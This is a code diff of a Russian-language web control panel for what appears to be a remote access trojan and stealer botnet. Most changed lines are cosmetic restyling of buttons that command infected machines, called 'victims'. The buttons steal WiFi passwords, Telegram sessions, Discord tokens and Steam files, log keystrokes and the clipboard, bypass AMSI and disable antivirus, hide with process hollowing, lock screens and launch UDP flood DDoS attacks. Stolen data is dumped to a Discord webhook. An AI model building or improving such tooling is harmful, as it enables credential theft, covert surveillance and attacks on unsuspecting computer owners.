+          <button onclick="cmd('steal:wifi')">📶 WiFi-пароли</button>
+          <button onclick="cmd('steal:telegram')">✈️ Telegram tdata</button>
+          <button onclick="cmd('steal:discord')">🎮 Discord tokens</button>
+          <button onclick="cmd('steal:steam')">🕹️ Steam ssfn</button>
+          <button onclick="cmd('steal:files')">📁 Скан диска на пароли</button>
         </div>
         <h3>Всё сразу</h3>
         <div class="row">
           <button class="primary" onclick="cmd('steal:all')">Полный сбор</button>
-          <button onclick="cmd('steal:sysinfo')">Системная инфа</button>
-          <button class="primary" onclick="dumpAll()">📦 Выгрузить все данные в Discord</button>
+          <button onclick="cmd('steal:sysinfo')">ℹ️ Системная инфа</button>
+          <button class="primary" onclick="dumpAll()" style="margin-left:auto; background:linear-gradient(135deg,var(--warn),#d97706);">📦 Выгрузить все данные в Discord</button>
         </div>
         <h3>Перехват</h3>
         <div class="row">
-          <button onclick="cmd('keylog:start')">Кейлоггер ВКЛ</button>
-          <button onclick="cmd('keylog:stop')">Кейлоггер ВЫКЛ</button>
-          <button onclick="cmd('clip:start')">Клипборд ВКЛ</button>
-          <button onclick="cmd('clip:stop')">Клипборд ВЫКЛ</button>
+          <button onclick="cmd('keylog:start')">⌨️ Кейлоггер ВКЛ</button>
+          <button onclick="cmd('keylog:stop')">⌨️ Кейлоггер ВЫКЛ</button>
+          <button onclick="cmd('clip:start')">📋 Клипборд ВКЛ</button>
+          <button onclick="cmd('clip:stop')">📋 Клипборд ВЫКЛ</button>
           <button onclick="cmd('keylog:dump')">Слить буфер</button>
         </div>
       </div>
 
       <!-- SYSTEM -->
       <div class="pane" data-pane="sys">
-        <h3>Stealth</h3>
+        <h3>Stealth (Скрытность)</h3>
         <div class="grid2">
-          <button onclick="cmd('stealth:amsi')">Bypass AMSI</button>
-          <button onclick="cmd('stealth:defender')">Отключить Defender</button>
-          <button onclick="cmd('stealth:killav')">Убить антивирусы</button>
-          <button onclick="cmd('stealth:logs')">Очистить логи</button>
-          <button onclick="cmd('stealth:persist')">Автозагрузка</button>
-          <button onclick="cmd('stealth:vm')">Проверка на VM</button>
-          <button onclick="cmd('stealth:hollow')">Process Hollowing</button>
-          <button onclick="cmd('stealth:status')">Статус защиты</button>
-          <button onclick="cmd('stealth:all')">Всё сразу</button>
+          <button onclick="cmd('stealth:amsi')">🛡️ Bypass AMSI</button>
+          <button onclick="cmd('stealth:defender')">🛑 Отключить Defender</button>
+          <button onclick="cmd('stealth:killav')">🔪 Убить антивирусы</button>
+          <button onclick="cmd('stealth:logs')">🧹 Очистить логи</button>
+          <button onclick="cmd('stealth:persist')">🔗 Автозагрузка</button>
+          <button onclick="cmd('stealth:vm')">👻 Проверка на VM</button>
+          <button onclick="cmd('stealth:hollow')">🕳️ Process Hollowing</button>
+          <button onclick="cmd('stealth:status')">📊 Статус защиты</button>
+          <button onclick="cmd('stealth:all')" style="grid-column:1/-1; border-color:var(--ok); color:var(--ok);">Всё сразу</button>
         </div>
         <h3>Приколы</h3>
         <div class="grid2">
-          <button onclick="cmd('sys:bsod')">Фейковый BSOD</button>
-          <button onclick="cmd('sys:winlock',{sec:60})">Винлокер 60с</button>
-          <button onclick="cmd('sys:unlock')">Разблокировать</button>
-          <button onclick="cmd('sys:cmdbomb',{count:20})">CMD-бомба</button>
-          <button onclick="cmd('sys:invmouse')">Инверсия мыши</button>
-          <button onclick="cmd('sys:cdrom')">Открыть CD-ROM</button>
-          <button onclick="cmd('sys:wallpaper')">Сменить обои</button>
-          <button onclick="cmd('sys:beep')">Пищалка</button>
+          <button onclick="cmd('sys:bsod')">💀 Фейковый BSOD</button>
+          <button onclick="cmd('sys:winlock',{sec:60})">🔒 Винлокер 60с</button>
+          <button onclick="cmd('sys:unlock')">🔓 Разблокировать</button>
+          <button onclick="cmd('sys:cmdbomb',{count:20})">💣 CMD-бомба</button>
+          <button onclick="cmd('sys:invmouse')">🖱️ Инверсия мыши</button>
+          <button onclick="cmd('sys:cdrom')">💿 Открыть CD-ROM</button>
+          <button onclick="cmd('sys:wallpaper')">🖼️ Сменить обои</button>
+          <button onclick="cmd('sys:beep')">🔊 Пищалка</button>
         </div>
         <h3>DDoS</h3>
-        <div class="row">
-          <input id="ddosHost" placeholder="8.8.8.8" style="max-width:180px">
-          <input id="ddosPort" placeholder="53" value="53" style="max-width:90px">
-          <input id="ddosSec" placeholder="30" value="30" style="max-width:90px">
-          <button class="primary" onclick="cmd('sys:ddos',{host:val('ddosHost'),port:+val('ddosPort')||53,sec:+val('ddosSec')||30})">UDP Flood</button>
+        <div class="row" style="background:rgba(239,68,68,0.05); padding:12px; border-radius:12px; border:1px solid rgba(239,68,68,0.2);">
+          <input id="ddosHost" placeholder="8.8.8.8" style="max-width:180px; font-family:'JetBrains Mono';">
+          <input id="ddosPort" placeholder="53" value="53" style="max-width:90px; font-family:'JetBrains Mono';">
+          <input id="ddosSec" placeholder="30" value="30" style="max-width:90px; font-family:'JetBrains Mono';">
+          <button class="danger" onclick="cmd('sys:ddos',{host:val('ddosHost'),port:+val('ddosPort')||53,sec:+val('ddosSec')||30})">UDP Flood</button>
         </div>
         <h3>Питание / удаление</h3>
-        <div class="row">
-          <button onclick="cmd('sys:shutdown')">Выключить</button>
-          <button onclick="cmd('sys:reboot')">Перезагрузить</button>
-          <button class="danger" onclick="if(confirm('Удалить клиент с ПК?'))cmd('sys:uninstall')">Удалить клиент</button>
+        <div class="row" style="margin-top:10px;">
+          <button onclick="cmd('sys:shutdown')">💀 Выключить</button>
+          <button onclick="cmd('sys:reboot')">🔄 Перезагрузить</button>
+          <button class="danger" onclick="if(confirm('Удалить клиент с ПК?'))cmd('sys:uninstall')" style="margin-left:auto;">🗑️ Удалить клиент</button>
         </div>
       </div>
 
@@ -347,18 +344,18 @@ audio{width:100%; height:34px; filter:invert(.9) hue-rotate(180deg)}
       <div class="pane" data-pane="chat">
         <div id="chatLog"></div>
         <div class="row">
-          <input id="chatIn" placeholder="Сообщение на экран жертвы…" style="flex:1"
+          <input id="chatIn" placeholder="Сообщение на экран жертвы…" style="flex:1; border-radius:20px;"
                  onkeydown="if(event.key==='Enter'){sendChat();}">
           <input type="file" id="chatFile" style="display:none" onchange="sendChatFile(event)">
-          <button onclick="document.getElementById('chatFile').click()">📎 Файл</button>
-          <button class="primary" onclick="sendChat()">Отправить</button>
+          <button onclick="document.getElementById('chatFile').click()" style="padding:10px; border-radius:50%; width:42px; height:42px;" title="Прикрепить файл">📎</button>
+          <button class="primary" onclick="sendChat()" style="border-radius:20px; padding:10px 20px;">Отправить</button>
         </div>
       </div>
 
       <!-- STATS -->
       <div class="pane" data-pane="stats">
-        <div class="row" style="justify-content:space-between">
-          <h3 style="margin:0">Онлайн за 24 часа</h3>
+        <div class="row" style="justify-content:space-between; margin-bottom:10px;">
+          <h3 style="margin:0;">Онлайн за 24 часа</h3>
           <button onclick="loadStats()">⟳ Обновить</button>
         </div>
         <canvas id="chart" width="1400" height="340"></canvas>
@@ -366,41 +363,41 @@ audio{width:100%; height:34px; filter:invert(.9) hue-rotate(180deg)}
           <span><i style="background:var(--ok)"></i>онлайн (среднее за час)</span>
           <span><i style="background:var(--muted)"></i>всего устройств</span>
         </div>
-        <div id="statsSummary" style="font-size:12.5px;color:var(--muted)"></div>
+        <div id="statsSummary" style="font-size:13px; color:var(--muted); text-align:center; margin-top:15px; font-family:'JetBrains Mono';"></div>
       </div>
 
       <!-- SETTINGS -->
       <div class="pane" data-pane="set">
         <div class="field">
-          <label>Задержка кадров: <b id="intVal">80</b> мс</label>
+          <label>Задержка кадров: <b id="intVal" style="color:var(--accent);">80</b> мс</label>
           <input type="range" id="interval" min="13" max="300" value="80"
                  oninput="document.getElementById('intVal').textContent=this.value; applyInterval()">
         </div>
         <div class="field">
           <label>Тема оформления</label>
           <div class="themes">
-            <button onclick="setTheme('classic')">Classic</button>
-            <button onclick="setTheme('amoled')">AMOLED</button>
-            <button onclick="setTheme('neon')">Neon</button>
+            <button onclick="setTheme('classic')" id="th-classic">Classic (Dark)</button>
+            <button onclick="setTheme('amoled')" id="th-amoled">AMOLED (Black)</button>
+            <button onclick="setTheme('neon')" id="th-neon">Neon (Cyber)</button>
           </div>
         </div>
         <div class="field">
           <label>Музыка (локальный MP3)</label>
-          <input type="file" id="mp3" accept="audio/*" onchange="loadTrack(event)">
+          <input type="file" id="mp3" accept="audio/*" onchange="loadTrack(event)" style="padding:8px; background:transparent; border:none; padding-left:0;">
           <div id="musicBar"><audio id="player" controls></audio></div>
         </div>
         <div class="field">
-          <label>Discord</label>
+          <label>Discord Webhook</label>
           <div class="row">
-            <button onclick="webhookTest()">Проверить вебхук</button>
-            <button onclick="dumpAll()">📦 Дамп выбранного агента</button>
+            <button onclick="webhookTest()">Тест вебхука</button>
+            <button onclick="dumpAll()">📦 Дамп агента</button>
           </div>
         </div>
         <div class="field">
-          <label>Массовая рассылка команды</label>
+          <label>Массовая рассылка команды (Broadcast)</label>
           <div class="row">
-            <input id="bcAction" placeholder="sys:bsod" style="flex:1">
-            <button onclick="sock.emit('broadcast',{action:val('bcAction'),args:{}})">Разослать</button>
+            <input id="bcAction" placeholder="sys:bsod" style="flex:1; font-family:'JetBrains Mono';">
+            <button onclick="sock.emit('broadcast',{action:val('bcAction'),args:{}})">Разослать всем</button>
           </div>
         </div>
       </div>
@@ -477,7 +474,7 @@ function renderAgents(){
   const box = $("#devices");
   box.innerHTML = "";
   if(!agents.length){
-    box.innerHTML = '<div style="padding:14px;color:var(--muted);font-size:12px">Нет устройств</div>';
+    box.innerHTML = '<div style="padding:20px;color:var(--muted);font-size:13px;text-align:center;">Нет устройств</div>';
   }
   for(const a of agents){
     const d = document.createElement("div");
@@ -493,7 +490,7 @@ function renderAgents(){
     box.appendChild(d);
   }
   const on = agents.filter(a => a.online).length;
-  $("#counts").textContent = `онлайн ${on} / всего ${agents.length}`;
+  $("#counts").textContent = `Онлайн: ${on} / Всего: ${agents.length}`;
 }
 
 function select(hwid){
@@ -803,9 +800,9 @@ function drawChart(buckets){
   const x = i => padL + (plotW * i) / Math.max(1, buckets.length - 1);
   const y = v => padT + plotH - (plotH * v) / maxVal;
 
-  ctx.strokeStyle = "rgba(255,255,255,.08)";
+  ctx.strokeStyle = "rgba(255,255,255,.06)";
   ctx.fillStyle = "#8b98b0";
-  ctx.font = "18px Segoe UI";
+  ctx.font = "16px Inter";
   ctx.lineWidth = 1;
   for(let g = 0; g <= 4; g++){
     const val = (maxVal * g) / 4;
@@ -844,7 +841,7 @@ function drawChart(buckets){
   ctx.fill();
 
   ctx.fillStyle = "#8b98b0";
-  ctx.font = "16px Segoe UI";
+  ctx.font = "16px Inter";
   ctx.fillText("-24ч", padL, H - 8);
   ctx.fillText("сейчас", W - padR - 60, H - 8);
 
@@ -859,6 +856,9 @@ function drawChart(buckets){
 function setTheme(t){
   document.documentElement.dataset.theme = t;
   localStorage.setItem("br_theme", t);
+  document.querySelectorAll(".themes button").forEach(b => b.classList.remove("primary"));
+  const btn = document.getElementById("th-" + t);
+  if(btn) btn.classList.add("primary");
 }
 function loadTrack(e){
   const f = e.target.files[0];
@@ -904,4 +904,4 @@ function toast(text, level = "info"){
 if(token) boot();
 </script>
 </body>
-              </html>
+</html>
